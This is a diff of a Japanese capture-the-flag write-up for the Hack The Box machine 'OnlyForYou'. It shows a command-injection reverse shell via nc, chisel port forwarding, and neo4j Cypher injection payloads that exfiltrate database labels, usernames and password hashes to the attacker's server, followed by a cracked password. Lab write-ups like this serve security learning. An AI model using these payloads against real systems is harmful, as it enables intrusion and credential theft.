@@ -315,12 +315,6 @@ Upgrade-Insecure-Requests: 1
 name=myname&email=myemail%40example.com|rm%20%2Ftmp%2Ff%3Bmkfifo%20%2Ftmp%2Ff%3Bcat%20%2Ftmp%2Ff%7Cbash%20-i%202%3E%261%7Cnc%2010.10.14.16%204242%20%3E%2Ftmp%2Ff&subject=subject&message=message
 ```
 
-### 使いやすいシェル
-
-```
-python3 -c'import pty;pty.spawn("/bin/bash")'
-```
-
 
 ```
 www-data@only4you:~$ id
@@ -361,11 +355,10 @@ tcp        0      0 127.0.0.1:8001          0.0.0.0:*               LISTEN      
 tcp        0      0 127.0.0.1:33060         0.0.0.0:*               LISTEN      -                   
 tcp6       0      0 127.0.0.1:7474          :::*                    LISTEN      -                   
 tcp6       0      0 :::22                   :::*                    LISTEN      -                   
-tcp6       0      0 127.0.0.1:7687          :::*                    LISTEN      -                   
-www-data@only4you:~$ 
-
+tcp6       0      0 127.0.0.1:7687          :::*                    LISTEN      -                
 ```
 
+### chiselでポートフォワード
 
 victim側にchiselをダウンロードさせる。
 （--limit-rateを制限をかけないと、途中で止まってします。）
@@ -377,34 +370,120 @@ $ wget --limit-rate=1k --tries=3 http://10.10.14.16:8000/chisel.zip
 chiselで3000, 8001をローカルにポートフォワードする。
 
 ```local
-$ chisel server --reverse --port 8000
+$ chisel server -p 8005 --reverse 
 ```
 
 ```server
-# chmod +x ./chisel
-# ./chisel client 10.10.14.16:8000 R:3000:172.17.0.1:3000 R:8001:172.17.0.1:8001
+# ./chisel client 10.10.14.16:8005 R:3000:127.0.0.1:3000 R:8001:127.0.0.1:8001
 ```
 
-localhostに向けてnmapをする。
 
+localhostに向けてnmapをする。
 ```
 ┌──(kali㉿kali)-[~/htb/onlyforyou]
 └─$ nmap -sV -sC -Pn -p 3000,8001 --min-rate 5000 -oN nmap.txt localhost   
-Starting Nmap 7.94 ( https://nmap.org ) at 2023-08-15 09:42 EDT
-Stats: 0:01:18 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
-Service scan Timing: About 0.00% done
-Stats: 0:01:23 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
-Service scan Timing: About 0.00% done
-Stats: 0:02:06 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
-Service scan Timing: About 0.00% done
-Nmap scan report for localhost (127.0.0.1)
-Host is up (0.0088s latency).
-Other addresses for localhost (not scanned): ::1
 
-PORT     STATE SERVICE      VERSION
-3000/tcp open  ppp?
-8001/tcp open  vcom-tunnel?
+PORT     STATE SERVICE VERSION                                                            
+3000/tcp open  ppp?                                                                       
+| fingerprint-strings:                                                                    
+|   GenericLines, Help, RTSPRequest:                                                      
+|     HTTP/1.1 400 Bad Request                                                            
+|     Content-Type: text/plain; charset=utf-8                                             
+|     Connection: close                                                                   
+|     Request                                                                             
+|   GetRequest:                                                                           
+|     HTTP/1.0 200 OK                                                                     
+|     Content-Type: text/html; charset=UTF-8                                              
+|     Set-Cookie: lang=en-US; Path=/; Max-Age=2147483647                                  
+|     Set-Cookie: i_like_gogs=cc2879fa9ec6da03; Path=/; HttpOnly                          
+|     Set-Cookie: _csrf=x4UeViA2q-FDzDPdXZJzVBJIlTY6MTY5MjE0ODg2MTc3NTA3NDIxNQ; Path=/; Do
+main=127.0.0.1; Expires=Thu, 17 Aug 2023 01:21:01 GMT; HttpOnly                           
+|     X-Content-Type-Options: nosniff                           
+...
+8001/tcp open  http    Gunicorn 20.0.4                                                    
+|_http-server-header: gunicorn/20.0.4                                                     
+| http-title: Login                                                                       
+|_Requested resource was /login                                                           
+1 service unrecognized despite returning data. If you know the service/version, please sub
+mit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :
+...
 ```
+
+下記にアクセスできる。
+http://localhost:3000
+http://localhost:8001
+
+### 8001: Loginページ
+8001の方はadmin/adminでは入れた。
+
+サイト内を見ると、バックグラウンドにDBがあることがわかる。
+また、最近neo4jというDBに移行したみたいだ。
+
+neo4jでinjectionを検索してみると、下記が見つかった。
+https://book.hacktricks.xyz/pentesting-web/sql-injection/cypher-injection-neo4j#extracting-information
+
+searchクリエに下記をURLエンコードしたものを入れることで、
+サーバ情報を取得できた。
+```
+' OR 1=1 WITH 1 as a  CALL dbms.components() YIELD name, versions, edition UNWIND versions as version LOAD CSV FROM 'http://10.10.14.16:80/?version=' + version + '&name=' + name + '&edition=' + edition as l RETURN 0 as _0 // 
+```
+
+```
+┌──(kali㉿kali)-[~/htb/onlyforyou]
+└─$ nc -lnvp 80                                                         
+listening on [any] 80 ...
+connect to [10.10.14.16] from (UNKNOWN) [10.10.11.210] 38482
+GET /?version=5.6.0&name=Neo4j Kernel&edition=community HTTP/1.1
+User-Agent: NeoLoadCSV_Java/17.0.6+10-Ubuntu-0ubuntu120.04.1
+Host: 10.10.14.16
+Accept: text/html, image/gif, image/jpeg, *; q=.2, */*; q=.2
+Connection: keep-alive
+```
+
+ラベルを見ると、user, employeeの２つあった。
+```
+'OR 1=1 WITH 1 as a CALL db.labels() yield label LOAD CSV FROM 'http://10.10.14.16/?label='+label as l RETURN 0 as _0 //
+
+
+┌──(kali㉿kali)-[~/htb/onlyforyou]
+└─$ python3 -m http.server 80                                                         
+Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
+10.10.11.210 - - [15/Aug/2023 22:04:44] "GET /?label=user HTTP/1.1" 200 -
+10.10.11.210 - - [15/Aug/2023 22:04:45] "GET /?label=employee HTTP/1.1" 200 -
+10.10.11.210 - - [15/Aug/2023 22:04:46] "GET /?label=user HTTP/1.1" 200 -
+10.10.11.210 - - [15/Aug/2023 22:04:46] "GET /?label=employee HTTP/1.1" 200 -
+```
+
+label=userを指定して、情報を列挙する。
+```
+' OR 1=1 WITH 1 as a MATCH (f:user) UNWIND keys(f) as p LOAD CSV FROM 'http://10.10.14.16/?' + p +'='+toString(f[p]) as l RETURN 0 as _0 //
+
+10.10.11.210 - - [15/Aug/2023 22:10:46] "GET /?username=admin HTTP/1.1" 200 -
+10.10.11.210 - - [15/Aug/2023 22:10:47] "GET /?password=a85e870c05825afeac63215d5e845aa7f3088cd15359ea88fa4061c6411c55f6 HTTP/1.1" 200 -
+10.10.11.210 - - [15/Aug/2023 22:10:48] "GET /?username=john HTTP/1.1" 200 -
+10.10.11.210 - - [15/Aug/2023 22:10:48] "GET /?password=8c6976e5b5410415bde908bd4dee15dfb167a9c873fc4bb8a81f6f2ab448a918 HTTP/1.1" 200 -
+10.10.11.210 - - [15/Aug/2023 22:10:49] "GET /?username=admin HTTP/1.1" 200 -
+10.10.11.210 - - [15/Aug/2023 22:10:49] "GET /?password=a85e870c05825afeac63215d5e845aa7f3088cd15359ea88fa4061c6411c55f6 HTTP/1.1" 200 -
+10.10.11.210 - - [15/Aug/2023 22:10:50] "GET /?username=john HTTP/1.1" 200 -
+10.10.11.210 - - [15/Aug/2023 22:10:51] "GET /?password=8c6976e5b5410415bde908bd4dee15dfb167a9c873fc4bb8a81f6f2ab448a918 HTTP/1.1" 200 -
+10.10.11.210 - - [15/Aug/2023 22:10:51] "GET /?username=admin HTTP/1.1" 200 -
+10.10.11.210 - - [15/Aug/2023 22:10:52] "GET /?password=a85e870c05825afeac63215d5e845aa7f3088cd15359ea88fa4061c6411c55f6 HTTP/1.1" 200 -
+10.10.11.210 - - [15/Aug/2023 22:10:53] "GET /?username=john HTTP/1.1" 200 -
+```
+
+パスワードはcrackstationでも解析できる。
+https://crackstation.net/
+
+johnのパスワードはThisIs4You
+
+上記でSSHできた！
+
+### 3000: Gogs (self-host git server)
+
+
+Gogsについては、john, administratorのアカウントあり。
+
+
 
 
 
